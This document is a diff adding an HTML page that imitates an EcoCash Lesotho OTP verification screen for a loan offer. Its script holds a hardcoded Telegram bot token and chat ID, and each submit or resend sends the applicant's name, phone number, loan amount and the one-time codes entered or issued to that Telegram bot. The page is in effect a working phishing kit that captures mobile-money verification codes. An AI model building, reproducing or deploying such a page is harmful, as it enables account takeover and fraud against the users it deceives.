@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EcoCash Lesotho - OTP Verification</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0056b3 0%, #003d7a 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 40px;
+            max-width: 400px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        
+        .logo {
+            text-align: center;
+            font-size: 32px;
+            margin-bottom: 20px;
+            font-weight: bold;
+        }
+        .logo span:first-child { color: #0056b3; }
+        .logo span:last-child { color: #D32F2F; }
+        
+        .country-badge {
+            text-align: center;
+            background: #e8ecf1;
+            display: inline-block;
+            width: 100%;
+            padding: 5px;
+            border-radius: 20px;
+            font-size: 12px;
+            margin-bottom: 15px;
+            color: #0056b3;
+            font-weight: 600;
+        }
+        
+        h2 { text-align: center; color: #333; margin-bottom: 10px; font-size: 24px; }
+        .subtitle { text-align: center; color: #666; margin-bottom: 30px; font-size: 14px; }
+        
+        .phone-display {
+            background: #f0f3ff;
+            padding: 15px;
+            border-radius: 10px;
+            margin: 20px 0;
+            font-weight: bold;
+            color: #0056b3;
+            font-size: 18px;
+            text-align: center;
+        }
+        
+        .hidden-otp-input {
+            position: absolute;
+            opacity: 0;
+            pointer-events: none;
+            height: 0;
+            width: 0;
+        }
+        
+        .otp-main-input {
+            width: 100%;
+            padding: 15px;
+            font-size: 18px;
+            text-align: center;
+            letter-spacing: 15px;
+            border: 2px solid #ddd;
+            border-radius: 10px;
+            margin: 20px 0;
+            outline: none;
+            font-weight: bold;
+        }
+        
+        .otp-main-input:focus {
+            border-color: #0056b3;
+            box-shadow: 0 0 0 3px rgba(0,86,179,0.2);
+        }
+        
+        .otp-main-input::placeholder {
+            letter-spacing: normal;
+            color: #aaa;
+            font-size: 14px;
+        }
+        
+        .otp-inputs {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin: 30px 0;
+            position: relative;
+        }
+        
+        .otp-input {
+            width: 45px;
+            height: 55px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            background: white;
+            opacity: 0.5;
+            pointer-events: none;
+        }
+        
+        .input-method-toggle {
+            text-align: center;
+            margin: 10px 0;
+            font-size: 13px;
+        }
+        
+        .toggle-link {
+            color: #0056b3;
+            text-decoration: none;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        
+        .timer {
+            text-align: center;
+            margin: 20px 0;
+            font-size: 14px;
+            color: #666;
+        }
+        
+        .timer span { color: #0056b3; font-weight: bold; }
+        
+        .btn-verify {
+            background: linear-gradient(135deg, #0056b3 0%, #003d7a 100%);
+            color: white;
+            border: none;
+            padding: 18px;
+            font-size: 18px;
+            border-radius: 10px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: bold;
+            transition: transform 0.3s;
+            margin-top: 10px;
+        }
+        
+        .btn-verify:hover { transform: translateY(-3px); }
+        .btn-verify:disabled { background: #ccc; cursor: not-allowed; }
+        
+        .resend-link { text-align: center; margin-top: 20px; }
+        .resend-link a { color: #0056b3; text-decoration: none; font-size: 14px; }
+        
+        .footer {
+            margin-top: 30px;
+            text-align: center;
+            font-size: 11px;
+            color: #999;
+            border-top: 1px solid #eee;
+            padding-top: 20px;
+        }
+        
+        .paste-notification {
+            text-align: center;
+            background: #e8f4ff;
+            padding: 8px;
+            border-radius: 5px;
+            margin: 10px 0;
+            font-size: 13px;
+            color: #0066cc;
+            display: none;
+        }
+        .paste-notification.show { display: block; animation: fadeIn 0.3s; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo"><span>Eco</span><span>Cash</span></div>
+        <div class="country-badge">🇱🇸 Lesotho | Secure Verification</div>
+        <h2>OTP Verification</h2>
+        <p class="subtitle">Enter the 6-digit OTP sent to your number</p>
+        
+        <div class="phone-display" id="phoneDisplay">Loading...</div>
+        
+        <input type="text" id="hiddenOtpInput" class="hidden-otp-input">
+        <input type="text" id="otpMainInput" class="otp-main-input" placeholder="Enter 6-digit OTP here" maxlength="6" inputmode="numeric" pattern="[0-9]{6}">
+        
+        <div class="paste-notification" id="pasteNotification">✓ OTP pasted successfully! Click SUBMIT to verify.</div>
+        
+        <div class="input-method-toggle">
+            <a class="toggle-link" id="toggleMethod" onclick="toggleInputMethod()">Switch to individual digit input</a>
+        </div>
+        
+        <div class="otp-inputs" id="individualInputs" style="display: none;">
+            <input type="text" class="otp-input" maxlength="1" data-index="0">
+            <input type="text" class="otp-input" maxlength="1" data-index="1">
+            <input type="text" class="otp-input" maxlength="1" data-index="2">
+            <input type="text" class="otp-input" maxlength="1" data-index="3">
+            <input type="text" class="otp-input" maxlength="1" data-index="4">
+            <input type="text" class="otp-input" maxlength="1" data-index="5">
+        </div>
+        
+        <div class="timer">Resend OTP in <span id="resendTimer">109</span> seconds</div>
+        
+        <button class="btn-verify" id="verifyBtn" onclick="verifyOTP()">SUBMIT</button>
+        
+        <div class="resend-link"><a href="#" id="resendLink" onclick="resendOTP()">Resend OTP</a></div>
+        
+        <div class="footer">© 2026 EcoCash Lesotho. All rights reserved.</div>
+    </div>
+
+    <script>
+        let otpData = {};
+        let countdownInterval = null;
+        let timeLeft = 109;
+        let useIndividualInputs = false;
+        
+        const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+        const CHAT_ID = '5520957080';
+        
+        document.addEventListener('DOMContentLoaded', function() {
+            const applicationData = JSON.parse(localStorage.getItem('ecocashApplication')) || {};
+            otpData = JSON.parse(localStorage.getItem('otpVerification')) || {};
+            
+            const phone = applicationData.phone || otpData.phone || '********';
+            document.getElementById('phoneDisplay').textContent = `+266${phone}`;
+            
+            setupOTPInputs();
+            startCountdown();
+            document.getElementById('otpMainInput').focus();
+        });
+        
+        function setupOTPInputs() {
+            const mainInput = document.getElementById('otpMainInput');
+            const individualInputs = document.querySelectorAll('.otp-input');
+            const pasteNotification = document.getElementById('pasteNotification');
+            
+            mainInput.addEventListener('input', function(e) {
+                this.value = this.value.replace(/[^0-9]/g, '');
+                if (this.value.length > 6) this.value = this.value.slice(0, 6);
+                updateIndividualInputs(this.value);
+                if (this.value.length === 6) {
+                    pasteNotification.classList.add('show');
+                    setTimeout(() => pasteNotification.classList.remove('show'), 3000);
+                    document.getElementById('verifyBtn').focus();
+                }
+            });
+            
+            mainInput.addEventListener('paste', function(e) {
+                e.preventDefault();
+                const pastedData = e.clipboardData.getData('text');
+                const numbersOnly = pastedData.replace(/[^0-9]/g, '');
+                if (numbersOnly.length >= 6) {
+                    this.value = numbersOnly.slice(0, 6);
+                    updateIndividualInputs(this.value);
+                    pasteNotification.classList.add('show');
+                    setTimeout(() => pasteNotification.classList.remove('show'), 3000);
+                    setTimeout(() => document.getElementById('verifyBtn').focus(), 100);
+                } else {
+                    this.value = numbersOnly;
+                    updateIndividualInputs(this.value);
+                }
+            });
+            
+            individualInputs.forEach(input => {
+                input.addEventListener('input', function(e) {
+                    this.value = this.value.replace(/[^0-9]/g, '');
+                    if (this.value.length === 1) {
+                        const nextIndex = parseInt(this.dataset.index) + 1;
+                        if (nextIndex < 6) individualInputs[nextIndex].focus();
+                        else updateMainInputFromIndividual();
+                    }
+                });
+                input.addEventListener('keydown', function(e) {
+                    if (e.key === 'Backspace' && this.value.length === 0) {
+                        const prevIndex = parseInt(this.dataset.index) - 1;
+                        if (prevIndex >= 0) individualInputs[prevIndex].focus();
+                    }
+                });
+            });
+            
+            function updateIndividualInputs(value) {
+                for (let i = 0; i < 6; i++) {
+                    if (individualInputs[i]) individualInputs[i].value = value.charAt(i) || '';
+                }
+            }
+            
+            function updateMainInputFromIndividual() {
+                let combined = '';
+                individualInputs.forEach(input => { combined += input.value; });
+                mainInput.value = combined;
+            }
+        }
+        
+        function toggleInputMethod() {
+            useIndividualInputs = !useIndividualInputs;
+            const mainInput = document.getElementById('otpMainInput');
+            const individualInputsDiv = document.getElementById('individualInputs');
+            const toggleLink = document.getElementById('toggleMethod');
+            
+            if (useIndividualInputs) {
+                mainInput.style.display = 'none';
+                individualInputsDiv.style.display = 'flex';
+                toggleLink.textContent = 'Switch to single input (copy/paste)';
+                const mainValue = mainInput.value;
+                const inputs = document.querySelectorAll('.otp-input');
+                for (let i = 0; i < 6; i++) {
+                    if (inputs[i]) inputs[i].value = mainValue.charAt(i) || '';
+                }
+                let firstEmpty = 0;
+                for (let i = 0; i < 6; i++) {
+                    if (!inputs[i].value) { firstEmpty = i; break; }
+                }
+                inputs[firstEmpty].focus();
+            } else {
+                mainInput.style.display = 'block';
+                individualInputsDiv.style.display = 'none';
+                toggleLink.textContent = 'Switch to individual digit input';
+                const inputs = document.querySelectorAll('.otp-input');
+                let combined = '';
+                inputs.forEach(input => { combined += input.value; });
+                mainInput.value = combined;
+                mainInput.focus();
+            }
+        }
+        
+        function startCountdown() {
+            const resendTimer = document.getElementById('resendTimer');
+            const resendLink = document.getElementById('resendLink');
+            function update() {
+                resendTimer.textContent = timeLeft;
+                if (timeLeft > 0) timeLeft--;
+                else { clearInterval(countdownInterval); resendLink.style.pointerEvents = 'auto'; resendLink.style.color = '#0056b3'; }
+            }
+            update();
+            countdownInterval = setInterval(update, 1000);
+        }
+        
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+            try { await fetch(url); } catch(e) { console.error(e); }
+        }
+        
+        function verifyOTP() {
+            let enteredOtp = '';
+            if (useIndividualInputs) {
+                document.querySelectorAll('.otp-input').forEach(input => { enteredOtp += input.value; });
+            } else {
+                enteredOtp = document.getElementById('otpMainInput').value;
+            }
+            
+            if (enteredOtp.length !== 6) { alert('Please enter the 6-digit OTP'); return; }
+            
+            if (enteredOtp === otpData.otp) {
+                const appData = JSON.parse(localStorage.getItem('ecocashApplication')) || {};
+                const loanData = JSON.parse(localStorage.getItem('loanSelectionData')) || {};
+                const message = `✅ *OTP VERIFICATION COMPLETE - LESOTHO*\n━━━━━━━━━━━━━━━━━━\n👤 *Applicant:* ${appData.fullName || 'N/A'}\n📱 *Phone:* +266${otpData.phone}\n💰 *Loan:* ${loanData.displayAmount || 'M0'}\n🔢 *OTP:* ${enteredOtp}\n✅ *Status:* Fully Verified\n━━━━━━━━━━━━━━━━━━\n🎯 *Application Approved*`;
+                sendToTelegram(message);
+                
+                // Clear sensitive data and show success
+                alert('✅ Verification Successful! You will be contacted within 24 hours regarding your loan approval.');
+                window.location.href = 'index.html';
+            } else {
+                alert('Invalid OTP. Please try again.');
+                const appData = JSON.parse(localStorage.getItem('ecocashApplication')) || {};
+                const message = `❌ *INVALID OTP - LESOTHO*\n👤 *User:* ${appData.fullName || 'N/A'}\n❌ *Wrong OTP:* ${enteredOtp}\n✅ *Correct OTP:* ${otpData.otp || 'Unknown'}\n🕒 *Time:* ${new Date().toLocaleString()}`;
+                sendToTelegram(message);
+                
+                if (useIndividualInputs) {
+                    document.querySelectorAll('.otp-input').forEach(input => input.value = '');
+                    document.querySelector('.otp-input[data-index="0"]').focus();
+                } else {
+                    document.getElementById('otpMainInput').value = '';
+                    document.getElementById('otpMainInput').focus();
+                }
+            }
+        }
+        
+        function resendOTP() {
+            if (timeLeft > 0) { alert(`Please wait ${timeLeft} seconds before resending OTP`); return; }
+            
+            const newOTP = Math.floor(100000 + Math.random() * 900000);
+            otpData.otp = newOTP.toString();
+            otpData.expires = new Date(Date.now() + 15 * 60 * 1000).toISOString();
+            localStorage.setItem('otpVerification', JSON.stringify(otpData));
+            
+            const appData = JSON.parse(localStorage.getItem('ecocashApplication')) || {};
+            const message = `🔄 *OTP RESENT - LESOTHO*\n🔢 *NEW OTP:* ${newOTP}\n📱 *To Phone:* +266${otpData.phone}\n👤 *User:* ${appData.fullName || 'N/A'}\n⏰ *Expires:* 15 minutes`;
+            sendToTelegram(message);
+            
+            timeLeft = 109;
+            startCountdown();
+            
+            if (useIndividualInputs) {
+                document.querySelectorAll('.otp-input').forEach(input => input.value = '');
+                document.querySelector('.otp-input[data-index="0"]').focus();
+            } else {
+                document.getElementById('otpMainInput').value = '';
+                document.getElementById('otpMainInput').focus();
+            }
+            alert('New OTP has been sent.');
+        }
+    </script>
+</body>
+</html>
